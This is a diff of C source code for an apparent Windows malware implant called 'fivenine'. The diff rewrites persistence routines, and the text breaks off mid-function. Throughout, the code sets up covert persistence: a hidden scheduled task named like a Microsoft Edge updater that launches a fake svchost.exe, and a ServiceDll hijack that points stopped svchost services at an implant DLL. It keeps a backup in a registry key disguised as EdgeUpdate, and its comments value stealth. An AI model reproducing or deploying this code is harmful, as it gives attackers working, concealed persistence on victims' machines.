@@ -1,592 +1,952 @@
+#include "fivenine.h"
+
 #include <windows.h>
 #include <winreg.h>
 #include <shlobj.h>
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
-#include "fivenine.h"
 
-#define TASK_NAME "MicrosoftEdgeUpdateTaskMachineCore"
+#define FVN_TASK_NAME "MicrosoftEdgeUpdateTaskMachineCore"
+#define FVN_BACKUP_KEY                           \
+    "SOFTWARE\\Microsoft\\EdgeUpdate\\Clients\\" \
+    "{8A69D345-D564-463C-AFF1-A69D9E530F96}"
 
-/* Clé de sauvegarde : chemins plausibles (mime le pattern EdgeUpdate),
- * discrets et accessibles en lecture/écriture par l'admin ET par SYSTEM. */
-#define SVC_BACKUP_KEY "SOFTWARE\\Microsoft\\EdgeUpdate\\Clients\\{8A69D345-D564-463C-AFF1-A69D9E530F96}"
-
-/* Services critiques ou sensibles qu'on refuse de détourner. */
-static const char *SVC_BLOCKLIST[] = {
-    "wuauserv", "BITS", "Themes", "EventLog", "Schedule", "DcomLaunch",
-    "RpcSs", "RpcEptMapper", "Dhcp", "Dnscache", "LanmanServer",
-    "LanmanWorkstation", "Netman", "NlaSvc", "WinDefend",
-    "SecurityHealthService", "mpssvc", "WlanSvc", "ShellHWDetection",
-    "AudioEndpointBuilder", "Audiosrv", "CryptSvc", "DeviceInstall",
-    "DsmSvc", "gpsvc", "iphlpsvc", "lmhosts", "netprofm", "nsi",
-    "PlugPlay", "Power", "ProfSvc", "SamSs", "SENS", "Spooler",
-    "SysMain", "UserManager", "W32Time", "Winmgmt", "WpnService",
-    "AppXSvc", "StateRepository", "CDPSvc", "WSearch", "Wecsvc",
-    "FontCache", "TermService", "BrokerInfrastructure",
-    "CoreMessagingRegistrar", "LSM", "StorSvc", "TimeBrokerSvc",
-    "TokenBroker", "WdiServiceHost", "WdiSystemHost", "WinHttpAutoProxySvc",
-    "WudfSvc", "MapsBroker", "UsoSvc", "hidserv", "bthserv", "BFE",
-    "KeyIso", "MSiSCSI", "VSS", "SessionEnv", "seclogon", "TapiSrv",
-    "Appinfo", "CscService", "Netlogon", "wmiApSrv", "RasMan",
-    "WbioSrvc", "TrkWks", "DusmSvc", "EventSystem", "OneSyncSvc",
-    "WpnUserService", "UmRdpService", "SstpSvc", "QWAVE",
-    NULL
+enum {
+    FVN_REG_SUBKEY_MAX = 512,
+    FVN_CMD_MAX = 2048,
+    FVN_WAIT_MS = 500,
+    FVN_WAIT_START_ATTEMPTS = 30,
+    FVN_WAIT_STOP_ATTEMPTS = 20,
+    FVN_SCHTASKS_TIMEOUT_MS = 5000,
+    FVN_FAILURE_RESET_PERIOD = 86400,
+    FVN_FAILURE_DELAY_MS = 5000
 };
 
-static int svc_is_blocked(const char *name) {
-    for (int i = 0; SVC_BLOCKLIST[i]; i++) {
-        if (_stricmp(name, SVC_BLOCKLIST[i]) == 0) return 1;
+typedef struct fvn_candidate_s {
+    char name[FIVENINE_NAME_MAX];
+    char dll[FIVENINE_DLL_PATH_MAX];
+    DWORD dll_type;
+    DWORD start_type;
+} fvn_candidate_s;
+
+static const char *const FVN_BLOCKLIST[] = {"wuauserv",
+                                            "BITS",
+                                            "Themes",
+                                            "EventLog",
+                                            "Schedule",
+                                            "DcomLaunch",
+                                            "RpcSs",
+                                            "RpcEptMapper",
+                                            "Dhcp",
+                                            "Dnscache",
+                                            "LanmanServer",
+                                            "LanmanWorkstation",
+                                            "Netman",
+                                            "NlaSvc",
+                                            "WinDefend",
+                                            "SecurityHealthService",
+                                            "mpssvc",
+                                            "WlanSvc",
+                                            "ShellHWDetection",
+                                            "AudioEndpointBuilder",
+                                            "Audiosrv",
+                                            "CryptSvc",
+                                            "DeviceInstall",
+                                            "DsmSvc",
+                                            "gpsvc",
+                                            "iphlpsvc",
+                                            "lmhosts",
+                                            "netprofm",
+                                            "nsi",
+                                            "PlugPlay",
+                                            "Power",
+                                            "ProfSvc",
+                                            "SamSs",
+                                            "SENS",
+                                            "Spooler",
+                                            "SysMain",
+                                            "UserManager",
+                                            "W32Time",
+                                            "Winmgmt",
+                                            "WpnService",
+                                            "AppXSvc",
+                                            "StateRepository",
+                                            "CDPSvc",
+                                            "WSearch",
+                                            "Wecsvc",
+                                            "FontCache",
+                                            "TermService",
+                                            "BrokerInfrastructure",
+                                            "CoreMessagingRegistrar",
+                                            "LSM",
+                                            "StorSvc",
+                                            "TimeBrokerSvc",
+                                            "TokenBroker",
+                                            "WdiServiceHost",
+                                            "WdiSystemHost",
+                                            "WinHttpAutoProxySvc",
+                                            "WudfSvc",
+                                            "MapsBroker",
+                                            "UsoSvc",
+                                            "hidserv",
+                                            "bthserv",
+                                            "BFE",
+                                            "KeyIso",
+                                            "MSiSCSI",
+                                            "VSS",
+                                            "SessionEnv",
+                                            "seclogon",
+                                            "TapiSrv",
+                                            "Appinfo",
+                                            "CscService",
+                                            "Netlogon",
+                                            "wmiApSrv",
+                                            "RasMan",
+                                            "WbioSrvc",
+                                            "TrkWks",
+                                            "DusmSvc",
+                                            "EventSystem",
+                                            "OneSyncSvc",
+                                            "WpnUserService",
+                                            "UmRdpService",
+                                            "SstpSvc",
+                                            "QWAVE",
+                                            NULL};
+
+static void fvn_set_message(char *out, size_t out_len, const char *message) {
+    if (out != NULL && out_len > 0U && message != NULL) {
+        (void)snprintf(out, out_len, "%s", message);
     }
-    return 0;
 }
 
-void RunSilentCommand(const char *command) {
-    STARTUPINFOA si;
-    PROCESS_INFORMATION pi;
-    ZeroMemory(&si, sizeof(si));
-    si.cb = sizeof(si);
-    si.dwFlags = STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-    ZeroMemory(&pi, sizeof(pi));
-
-    CreateProcessA(NULL, (LPSTR)command, NULL, NULL, FALSE,
-                   CREATE_NO_WINDOW | DETACHED_PROCESS,
-                   NULL, NULL, &si, &pi);
-
-    if (pi.hProcess) CloseHandle(pi.hProcess);
-    if (pi.hThread) CloseHandle(pi.hThread);
-}
-
-int fivenine_install(void)
-{
-    char localappdata[MAX_PATH];
-    GetEnvironmentVariableA("LOCALAPPDATA", localappdata, MAX_PATH);
-
-    char hidden_exe[MAX_PATH];
-    snprintf(hidden_exe, MAX_PATH, "%s\\Microsoft\\Windows\\WebCache\\svchost.exe", localappdata);
-
-    char cmd[1024];
-    // On utilise 'cmd /c' pour être sûr que la commande passe
-    snprintf(cmd, sizeof(cmd),
-             "cmd.exe /c schtasks /create /tn \"MicrosoftEdgeUpdateTaskMachineCore\" /tr \"\\\"%s\\\"\" /sc onlogon /f",
-             hidden_exe);
-
-    STARTUPINFOA si = { 0 };
-    PROCESS_INFORMATION pi = { 0 };
-    si.cb = sizeof(si);
-    si.dwFlags = STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-
-    if (!CreateProcessA(NULL, cmd, NULL, NULL, FALSE,
-                   CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
-        return -1;
-                   }
-
-    WaitForSingleObject(pi.hProcess, 5000);
-    DWORD exit_code = 0;
-    GetExitCodeProcess(pi.hProcess, &exit_code);
-
-    CloseHandle(pi.hProcess);
-    CloseHandle(pi.hThread);
-
-    return (int)exit_code;
-}
-
-int fivenine_uninstall(void)
-{
-    char cmd[512];
-    snprintf(cmd, sizeof(cmd), "schtasks /delete /tn \"%s\" /f", TASK_NAME);
-
-    RunSilentCommand(cmd);
-    return 0;
-}
-
-int fivenine_is_installed(void)
-{
-    char cmd[512];
-    snprintf(cmd, sizeof(cmd), "schtasks /query /tn \"%s\"", TASK_NAME);
-
-    char full_cmd[1024];
-    snprintf(full_cmd, sizeof(full_cmd), "%s > nul 2>&1", cmd);
-
-    int rc = system(full_cmd);
-    return (rc == 0) ? 1 : 0;
-}
-
-/* ==========================================================
- * PERSISTANCE SERVICE MINIMALE (SVC_PERSIST_MIN) — faible bruit
- * ========================================================== */
-
-/* définie plus bas (section ServiceDll hijack) */
-static int svc_read_servicedll(const char *svc_name, char *dll_out, size_t dll_len,
-                               DWORD *type_out);
-
-/* État original gardé EN MÉMOIRE (pas de backup registre séparé). */
-static char  g_min_svc_name[256];
-static char  g_min_orig_dll[MAX_PATH];
-static DWORD g_min_orig_dll_type = REG_EXPAND_SZ;
-
-/* Comme svc_write_servicedll mais restaure le type registre d'origine. */
-static int svc_write_servicedll_typed(const char *svc_name, const char *dll_path,
-                                      DWORD reg_type) {
-    char subkey[512];
-    snprintf(subkey, sizeof(subkey),
-             "SYSTEM\\CurrentControlSet\\Services\\%s\\Parameters", svc_name);
-
-    HKEY hk;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_SET_VALUE, &hk)
-        != ERROR_SUCCESS)
-        return -1;
-
-    LONG rc = RegSetValueExA(hk, "ServiceDll", 0, reg_type,
-                             (const BYTE *)dll_path,
-                             (DWORD)(strlen(dll_path) + 1));
-    RegCloseKey(hk);
-    return (rc == ERROR_SUCCESS) ? 0 : -1;
-}
-
-/* Candidat MINIMAL : svchost arrêté, non désactivé, hors blocklist,
- * DÉJÀ SERVICE_AUTO_START, avec ServiceDll. */
-static int svc_find_candidate_min(SC_HANDLE scm, char *name_out, size_t name_len,
-                                  char *dll_out, size_t dll_len,
-                                  DWORD *dll_type_out) {
-    DWORD needed = 0, returned = 0;
-    EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
-                          SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
-                          SERVICE_STATE_ALL, NULL, 0, &needed, &returned,
-                          NULL, NULL);
-    if (needed == 0) return -1;
-
-    ENUM_SERVICE_STATUS_PROCESSA *svcs =
-        (ENUM_SERVICE_STATUS_PROCESSA *)malloc(needed);
-    if (!svcs) return -1;
-
-    if (!EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
-                               SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
-                               SERVICE_STATE_ALL, (LPBYTE)svcs, needed, &needed,
-                               &returned, NULL, NULL)) {
-        free(svcs);
-        return -1;
+static bool fvn_copy_string(char *dst, size_t dst_len, const char *src) {
+    if (dst == NULL || dst_len == 0U || src == NULL) {
+        return false;
     }
 
-    int found = -1;
-    for (DWORD i = 0; i < returned; i++) {
-        const char *name = svcs[i].lpServiceName;
-        if (svcs[i].ServiceStatusProcess.dwCurrentState != SERVICE_STOPPED)
-            continue;
-        if (svc_is_blocked(name))
-            continue;
+    const int written = snprintf(dst, dst_len, "%s", src);
+    return written >= 0 && (size_t)written < dst_len;
+}
 
-        SC_HANDLE svc = OpenServiceA(scm, name, SERVICE_QUERY_CONFIG);
-        if (!svc) continue;
+static bool fvn_is_blocked(const char *name) {
+    if (name == NULL) {
+        return true;
+    }
 
-        QUERY_SERVICE_CONFIGA *cfg = NULL;
-        DWORD cfg_needed = 0;
-        QueryServiceConfigA(svc, NULL, 0, &cfg_needed);
-        if (cfg_needed > 0) {
-            cfg = (QUERY_SERVICE_CONFIGA *)malloc(cfg_needed);
-            if (cfg && QueryServiceConfigA(svc, cfg, cfg_needed, &cfg_needed)) {
-                if (cfg->dwStartType == SERVICE_AUTO_START &&       /* déjà auto */
-                    cfg->dwStartType != SERVICE_DISABLED &&
-                    cfg->lpBinaryPathName &&
-                    strstr(cfg->lpBinaryPathName, "svchost.exe") != NULL) {
-                    if (svc_read_servicedll(name, dll_out, dll_len,
-                                            dll_type_out) == 0) {
-                        strncpy(name_out, name, name_len - 1);
-                        name_out[name_len - 1] = '\0';
-                        found = 0;
-                    }
-                }
-            }
-            free(cfg);
+    for (size_t i = 0U; FVN_BLOCKLIST[i] != NULL; i++) {
+        if (_stricmp(name, FVN_BLOCKLIST[i]) == 0) {
+            return true;
         }
-        CloseServiceHandle(svc);
-        if (found == 0) break;
     }
-    free(svcs);
-    return found;
+
+    return false;
 }
 
-int fivenine_min_svc_install(const char *dll_path, char *info_out, size_t info_len) {
-    if (!dll_path || !dll_path[0]) return FSVC_MIN_ERR_MODIFY;
-    if (!IsUserAnAdmin()) {
-        snprintf(info_out, info_len, "prerequis: admin/SYSTEM deja present requis (pas runas)");
-        return FSVC_MIN_ERR_NOT_ADMIN;
+static bool fvn_contains_ci(const char *haystack, const char *needle) {
+    if (haystack == NULL || needle == NULL || needle[0] == '\0') {
+        return false;
     }
 
-    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_ENUMERATE_SERVICE);
-    if (!scm) {
-        snprintf(info_out, info_len, "OpenSCManager a echoue (err=%lu)", GetLastError());
-        return FSVC_MIN_ERR_NO_SCM;
+    const size_t needle_len = strlen(needle);
+    for (const char *cursor = haystack; *cursor != '\0'; cursor++) {
+        if (_strnicmp(cursor, needle, needle_len) == 0) {
+            return true;
+        }
     }
 
-    char svc_name[256] = {0};
-    char orig_dll[MAX_PATH] = {0};
-    DWORD orig_dll_type = REG_EXPAND_SZ;
-
-    if (svc_find_candidate_min(scm, svc_name, sizeof(svc_name),
-                               orig_dll, sizeof(orig_dll), &orig_dll_type) != 0) {
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len,
-                 "aucun service svchost eligible (arrete + AUTO_START + ServiceDll) trouve");
-        return FSVC_MIN_ERR_NO_CANDIDAT;
-    }
-
-    /* UNE seule ecriture : ServiceDll. Pas de changement de type demarrage. */
-    if (svc_write_servicedll_typed(svc_name, dll_path, REG_EXPAND_SZ) != 0) {
-        CloseServiceHandle(scm);
-        snprintf(info_out, info_len, "remplacement ServiceDll impossible (err=%lu)", GetLastError());
-        return FSVC_MIN_ERR_MODIFY;
-    }
-
-    /* sauvegarde EN MEMOIRE (pas de cle registre backup) pour SVC_UNPERSIST_MIN */
-    strncpy(g_min_svc_name, svc_name, sizeof(g_min_svc_name) - 1);
-    g_min_svc_name[sizeof(g_min_svc_name) - 1] = '\0';
-    strncpy(g_min_orig_dll, orig_dll, sizeof(g_min_orig_dll) - 1);
-    g_min_orig_dll[sizeof(g_min_orig_dll) - 1] = '\0';
-    g_min_orig_dll_type = orig_dll_type;
-
-    CloseServiceHandle(scm);
-    snprintf(info_out, info_len,
-             "svc=%s ServiceDll->implant (1 ecriture, deja AUTO_START, pas runas/schtasks/backup/restart)",
-             svc_name);
-    return 0;
+    return false;
 }
 
-int fivenine_min_svc_uninstall(char *info_out, size_t info_len) {
-    if (!IsUserAnAdmin()) {
-        snprintf(info_out, info_len, "prerequis: admin/SYSTEM deja present requis (pas runas)");
-        return FSVC_MIN_ERR_NOT_ADMIN;
-    }
-    if (!g_min_svc_name[0] || !g_min_orig_dll[0]) {
-        snprintf(info_out, info_len,
-                 "pas d'etat original en memoire (session autre ?) -> snapshot restauration manuelle");
-        return FSVC_MIN_ERR_NO_STATE;
+static bool fvn_dll_is_implant(const char *dll, const char *implant_dll) {
+    if (dll == NULL || dll[0] == '\0') {
+        return false;
     }
 
-    int rc = svc_write_servicedll_typed(g_min_svc_name, g_min_orig_dll,
-                                        g_min_orig_dll_type);
-    snprintf(info_out, info_len, "svc=%s ServiceDll restaure (%s)",
-             g_min_svc_name, rc == 0 ? "ok" : "echec");
-    g_min_svc_name[0] = '\0';
-    g_min_orig_dll[0] = '\0';
-    return rc == 0 ? 0 : FSVC_MIN_ERR_MODIFY;
+    if (implant_dll != NULL && implant_dll[0] != '\0' && _stricmp(dll, implant_dll) == 0) {
+        return true;
+    }
+
+    return fvn_contains_ci(dll, "\\WebCache\\svchost.dll");
 }
 
-/* ==========================================================
- * PERSISTANCE PAR SERVICE EXISTANT (ServiceDll hijack, svchost)
- * ========================================================== */
+static bool fvn_registry_path(char *out, size_t out_len, const char *service) {
+    if (out == NULL || out_len == 0U || service == NULL || service[0] == '\0') {
+        return false;
+    }
 
-static int svc_read_servicedll(const char *svc_name, char *dll_out, size_t dll_len,
+    const int written =
+        snprintf(out, out_len, "SYSTEM\\CurrentControlSet\\Services\\%s\\Parameters", service);
+    return written >= 0 && (size_t)written < out_len;
+}
+
+static bool fvn_reg_get_string(HKEY key, const char *value_name, char *out, size_t out_len,
                                DWORD *type_out) {
-    char subkey[512];
-    snprintf(subkey, sizeof(subkey),
-             "SYSTEM\\CurrentControlSet\\Services\\%s\\Parameters", svc_name);
-
-    HKEY hk;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_QUERY_VALUE, &hk)
-        != ERROR_SUCCESS)
-        return -1;
-
-    DWORD size = (DWORD)dll_len;
-    LONG rc = RegQueryValueExA(hk, "ServiceDll", NULL, type_out,
-                               (LPBYTE)dll_out, &size);
-    RegCloseKey(hk);
-    return (rc == ERROR_SUCCESS) ? 0 : -1;
-}
-
-static int svc_write_servicedll(const char *svc_name, const char *dll_path) {
-    char subkey[512];
-    snprintf(subkey, sizeof(subkey),
-             "SYSTEM\\CurrentControlSet\\Services\\%s\\Parameters", svc_name);
-
-    HKEY hk;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_SET_VALUE, &hk)
-        != ERROR_SUCCESS)
-        return -1;
-
-    /* REG_EXPAND_SZ : cohérent avec les valeurs d'origine du SCM. */
-    LONG rc = RegSetValueExA(hk, "ServiceDll", 0, REG_EXPAND_SZ,
-                             (const BYTE *)dll_path,
-                             (DWORD)(strlen(dll_path) + 1));
-    RegCloseKey(hk);
-    return (rc == ERROR_SUCCESS) ? 0 : -1;
-}
-
-static int svc_save_backup(const char *svc_name, DWORD orig_start,
-                           const char *orig_dll, DWORD orig_dll_type) {
-    HKEY hk;
-    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, SVC_BACKUP_KEY, 0, NULL, 0,
-                        KEY_SET_VALUE, NULL, &hk, NULL) != ERROR_SUCCESS)
-        return -1;
-
-    LONG rc = RegSetValueExA(hk, "SvcName", 0, REG_SZ,
-                             (const BYTE *)svc_name,
-                             (DWORD)(strlen(svc_name) + 1));
-    if (rc == ERROR_SUCCESS)
-        rc = RegSetValueExA(hk, "OrigStart", 0, REG_DWORD,
-                            (const BYTE *)&orig_start, sizeof(DWORD));
-    if (rc == ERROR_SUCCESS)
-        rc = RegSetValueExA(hk, "OrigDll", 0, orig_dll_type,
-                            (const BYTE *)orig_dll,
-                            (DWORD)(strlen(orig_dll) + 1));
-    RegCloseKey(hk);
-    return (rc == ERROR_SUCCESS) ? 0 : -1;
-}
-
-static int svc_load_backup(char *svc_name, size_t name_len, DWORD *orig_start,
-                           char *orig_dll, size_t dll_len, DWORD *dll_type) {
-    HKEY hk;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, SVC_BACKUP_KEY, 0, KEY_QUERY_VALUE, &hk)
-        != ERROR_SUCCESS)
-        return -1;
-
-    DWORD size = (DWORD)name_len;
-    if (RegQueryValueExA(hk, "SvcName", NULL, NULL, (LPBYTE)svc_name, &size)
-        != ERROR_SUCCESS) {
-        RegCloseKey(hk);
-        return -1;
-    }
-    size = sizeof(DWORD);
-    if (RegQueryValueExA(hk, "OrigStart", NULL, NULL, (LPBYTE)orig_start, &size)
-        != ERROR_SUCCESS) {
-        RegCloseKey(hk);
-        return -1;
-    }
-    size = (DWORD)dll_len;
-    if (RegQueryValueExA(hk, "OrigDll", NULL, dll_type, (LPBYTE)orig_dll, &size)
-        != ERROR_SUCCESS) {
-        RegCloseKey(hk);
-        return -1;
-    }
-    RegCloseKey(hk);
-    return 0;
-}
-
-static int svc_delete_backup(void) {
-    LONG rc = RegDeleteKeyA(HKEY_LOCAL_MACHINE, SVC_BACKUP_KEY);
-    return (rc == ERROR_SUCCESS || rc == ERROR_FILE_NOT_FOUND) ? 0 : -1;
-}
-
-/* Cherche un candidat : service svchost (WIN32_SHARE_PROCESS, binaire
- * svchost.exe), arrêté, non désactivé, non bloqué, doté d'un ServiceDll. */
-static int svc_find_candidate(SC_HANDLE scm, char *name_out, size_t name_len,
-                              char *dll_out, size_t dll_len,
-                              DWORD *dll_type_out, DWORD *start_out) {
-    DWORD needed = 0, returned = 0;
-    EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
-                          SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
-                          SERVICE_STATE_ALL, NULL, 0, &needed, &returned,
-                          NULL, NULL);
-    if (needed == 0) return -1;
-
-    ENUM_SERVICE_STATUS_PROCESSA *svcs =
-        (ENUM_SERVICE_STATUS_PROCESSA *)malloc(needed);
-    if (!svcs) return -1;
-
-    if (!EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO,
-                               SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS,
-                               SERVICE_STATE_ALL, (LPBYTE)svcs, needed, &needed,
-                               &returned, NULL, NULL)) {
-        free(svcs);
-        return -1;
+    if (key == NULL || value_name == NULL || out == NULL || out_len == 0U ||
+        out_len > (size_t)MAXDWORD) {
+        return false;
     }
 
-    int found = -1;
-    for (DWORD i = 0; i < returned; i++) {
-        const char *name = svcs[i].lpServiceName;
-        if (svcs[i].ServiceStatusProcess.dwCurrentState != SERVICE_STOPPED)
+    DWORD type = 0;
+    DWORD size = (DWORD)out_len;
+    const LONG result = RegQueryValueExA(key, value_name, NULL, &type, (LPBYTE)out, &size);
+    if (result != ERROR_SUCCESS || size == 0U || (type != REG_SZ && type != REG_EXPAND_SZ)) {
+        return false;
+    }
+
+    out[out_len - 1U] = '\0';
+    if (type_out != NULL) {
+        *type_out = type;
+    }
+    return out[0] != '\0';
+}
+
+static bool fvn_reg_set_string(HKEY key, const char *value_name, const char *value, DWORD type) {
+    if (key == NULL || value_name == NULL || value == NULL ||
+        (type != REG_SZ && type != REG_EXPAND_SZ)) {
+        return false;
+    }
+
+    const size_t value_len = strlen(value) + 1U;
+    if (value_len > (size_t)MAXDWORD) {
+        return false;
+    }
+
+    return RegSetValueExA(key, value_name, 0, type, (const BYTE *)value, (DWORD)value_len) ==
+           ERROR_SUCCESS;
+}
+
+static bool fvn_service_read_dll(const char *service, char *dll_out, size_t dll_len,
+                                 DWORD *type_out) {
+    if (service == NULL || dll_out == NULL || dll_len == 0U) {
+        return false;
+    }
+
+    char subkey[FVN_REG_SUBKEY_MAX] = {0};
+    if (!fvn_registry_path(subkey, sizeof(subkey), service)) {
+        return false;
+    }
+
+    HKEY key = NULL;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_QUERY_VALUE, &key) != ERROR_SUCCESS) {
+        return false;
+    }
+
+    const bool result = fvn_reg_get_string(key, "ServiceDll", dll_out, dll_len, type_out);
+    RegCloseKey(key);
+    return result;
+}
+
+static bool fvn_service_write_dll_typed(const char *service, const char *dll, DWORD type) {
+    if (service == NULL || dll == NULL || dll[0] == '\0') {
+        return false;
+    }
+
+    char subkey[FVN_REG_SUBKEY_MAX] = {0};
+    if (!fvn_registry_path(subkey, sizeof(subkey), service)) {
+        return false;
+    }
+
+    const size_t dll_len = strlen(dll) + 1U;
+    if (dll_len > (size_t)MAXDWORD) {
+        return false;
+    }
+
+    HKEY key = NULL;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_SET_VALUE, &key) != ERROR_SUCCESS) {
+        return false;
+    }
+
+    const LONG result =
+        RegSetValueExA(key, "ServiceDll", 0, type, (const BYTE *)dll, (DWORD)dll_len);
+    RegCloseKey(key);
+    return result == ERROR_SUCCESS;
+}
+
+static bool fvn_service_write_dll(const char *service, const char *dll) {
+    return fvn_service_write_dll_typed(service, dll, REG_EXPAND_SZ);
+}
+
+/* Backup lives in an EdgeUpdate-like key readable by admin and SYSTEM. */
+static bool fvn_backup_save(const fvn_candidate_s *candidate) {
+    if (candidate == NULL) {
+        return false;
+    }
+
+    HKEY key = NULL;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE, FVN_BACKUP_KEY, 0, NULL, 0, KEY_SET_VALUE, NULL, &key,
+                        NULL) != ERROR_SUCCESS) {
+        return false;
+    }
+
+    bool ok = fvn_reg_set_string(key, "SvcName", candidate->name, REG_SZ);
+    if (ok) {
+        ok = RegSetValueExA(key, "OrigStart", 0, REG_DWORD, (const BYTE *)&candidate->start_type,
+                            sizeof(candidate->start_type)) == ERROR_SUCCESS;
+    }
+    if (ok) {
+        ok = fvn_reg_set_string(key, "OrigDll", candidate->dll, candidate->dll_type);
+    }
+
+    RegCloseKey(key);
+    return ok;
+}
+
+static bool fvn_backup_load(char *service_out, size_t service_len, char *dll_out, size_t dll_len,
+                            DWORD *start_out, DWORD *type_out) {
+    if (service_out == NULL || dll_out == NULL || start_out == NULL || type_out == NULL ||
+        service_len == 0U || dll_len == 0U) {
+        return false;
+    }
+
+    HKEY key = NULL;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, FVN_BACKUP_KEY, 0, KEY_QUERY_VALUE, &key) !=
+        ERROR_SUCCESS) {
+        return false;
+    }
+
+    bool ok = fvn_reg_get_string(key, "SvcName", service_out, service_len, NULL);
+    if (ok) {
+        ok = fvn_reg_get_string(key, "OrigDll", dll_out, dll_len, type_out);
+    }
+    if (ok) {
+        DWORD size = (DWORD)sizeof(*start_out);
+        ok = RegQueryValueExA(key, "OrigStart", NULL, NULL, (LPBYTE)start_out, &size) ==
+             ERROR_SUCCESS;
+    }
+
+    RegCloseKey(key);
+    return ok;
+}
+
+static bool fvn_backup_delete(void) {
+    const LONG result = RegDeleteKeyA(HKEY_LOCAL_MACHINE, FVN_BACKUP_KEY);
+    return result == ERROR_SUCCESS || result == ERROR_FILE_NOT_FOUND;
+}
+
+static bool fvn_enum_services(SC_HANDLE scm, ENUM_SERVICE_STATUS_PROCESSA **services_out,
+                              DWORD *count_out) {
+    if (scm == NULL || services_out == NULL || count_out == NULL) {
+        return false;
+    }
+
+    const DWORD service_type = (DWORD)(SERVICE_WIN32_OWN_PROCESS | SERVICE_WIN32_SHARE_PROCESS);
+    DWORD needed = 0;
+    DWORD returned = 0;
+    (void)EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO, service_type, SERVICE_STATE_ALL, NULL, 0,
+                                &needed, &returned, NULL, NULL);
+    if (needed == 0U) {
+        return false;
+    }
+
+    ENUM_SERVICE_STATUS_PROCESSA *services = (ENUM_SERVICE_STATUS_PROCESSA *)malloc((size_t)needed);
+    if (services == NULL) {
+        return false;
+    }
+
+    if (!EnumServicesStatusExA(scm, SC_ENUM_PROCESS_INFO, service_type, SERVICE_STATE_ALL,
+                               (LPBYTE)services, needed, &needed, &returned, NULL, NULL)) {
+        free(services);
+        return false;
+    }
+
+    *services_out = services;
+    *count_out = returned;
+    return true;
+}
+
+static bool fvn_query_config(SC_HANDLE service, QUERY_SERVICE_CONFIGA **config_out) {
+    if (service == NULL || config_out == NULL) {
+        return false;
+    }
+
+    DWORD needed = 0;
+    (void)QueryServiceConfigA(service, NULL, 0, &needed);
+    if (needed == 0U) {
+        return false;
+    }
+
+    QUERY_SERVICE_CONFIGA *config = (QUERY_SERVICE_CONFIGA *)malloc((size_t)needed);
+    if (config == NULL) {
+        return false;
+    }
+
+    if (!QueryServiceConfigA(service, config, needed, &needed)) {
+        free(config);
+        return false;
+    }
+
+    *config_out = config;
+    return true;
+}
+
+static bool fvn_candidate_from_service(SC_HANDLE scm, const char *service_name, bool require_auto,
+                                       const char *implant_dll, fvn_candidate_s *candidate) {
+    if (scm == NULL || service_name == NULL || candidate == NULL) {
+        return false;
+    }
+
+    SC_HANDLE service = OpenServiceA(scm, service_name, SERVICE_QUERY_CONFIG);
+    if (service == NULL) {
+        return false;
+    }
+
+    QUERY_SERVICE_CONFIGA *config = NULL;
+    bool ok = false;
+
+    if (!fvn_query_config(service, &config)) {
+        goto cleanup;
+    }
+    if (config->dwStartType == SERVICE_DISABLED ||
+        (require_auto && config->dwStartType != SERVICE_AUTO_START) ||
+        config->lpBinaryPathName == NULL ||
+        strstr(config->lpBinaryPathName, "svchost.exe") == NULL) {
+        goto cleanup;
+    }
+    if (!fvn_service_read_dll(service_name, candidate->dll, sizeof(candidate->dll),
+                              &candidate->dll_type)) {
+        goto cleanup;
+    }
+    if (fvn_dll_is_implant(candidate->dll, implant_dll)) {
+        goto cleanup;
+    }
+    if (!fvn_copy_string(candidate->name, sizeof(candidate->name), service_name)) {
+        goto cleanup;
+    }
+
+    candidate->start_type = config->dwStartType;
+    ok = true;
+
+cleanup:
+    free(config);
+    CloseServiceHandle(service);
+    return ok;
+}
+
+/* Only stopped svchost services with an existing ServiceDll are eligible. */
+static bool fvn_find_candidate(SC_HANDLE scm, bool require_auto, const char *implant_dll,
+                               fvn_candidate_s *candidate) {
+    if (scm == NULL || candidate == NULL) {
+        return false;
+    }
+
+    ENUM_SERVICE_STATUS_PROCESSA *services = NULL;
+    DWORD count = 0;
+    if (!fvn_enum_services(scm, &services, &count)) {
+        return false;
+    }
+
+    bool found = false;
+    for (DWORD i = 0U; i < count; i++) {
+        const char *name = services[i].lpServiceName;
+        if (services[i].ServiceStatusProcess.dwCurrentState != SERVICE_STOPPED) {
             continue;
-        if (svc_is_blocked(name))
-            continue;
-
-        SC_HANDLE svc = OpenServiceA(scm, name, SERVICE_QUERY_CONFIG);
-        if (!svc) continue;
-
-        QUERY_SERVICE_CONFIGA *cfg = NULL;
-        DWORD cfg_needed = 0;
-        QueryServiceConfigA(svc, NULL, 0, &cfg_needed);
-        if (cfg_needed > 0) {
-            cfg = (QUERY_SERVICE_CONFIGA *)malloc(cfg_needed);
-            if (cfg && QueryServiceConfigA(svc, cfg, cfg_needed, &cfg_needed)) {
-                if (cfg->dwStartType != SERVICE_DISABLED &&
-                    cfg->lpBinaryPathName &&
-                    strstr(cfg->lpBinaryPathName, "svchost.exe") != NULL) {
-                    if (svc_read_servicedll(name, dll_out, dll_len,
-                                            dll_type_out) == 0) {
